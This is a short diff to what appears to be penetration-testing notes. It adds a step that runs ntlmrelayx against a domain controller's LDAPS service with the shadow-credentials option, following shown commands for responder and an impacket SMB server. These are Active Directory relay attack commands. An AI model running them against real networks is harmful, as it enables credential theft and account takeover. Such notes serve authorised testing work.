@@ -19,3 +19,9 @@ sudo responder -I eth0
 ```bash
 sudo impacket-smbserver synacktiv . -smb2support -username somename -password anything 
 ```
+3. Start ntkmrelay to LDAPS
+```bash
+python3 ntlmrelayx.py -t ldaps://<dc-ip> --shadow-credentials --no-smb-server
+```
+
+
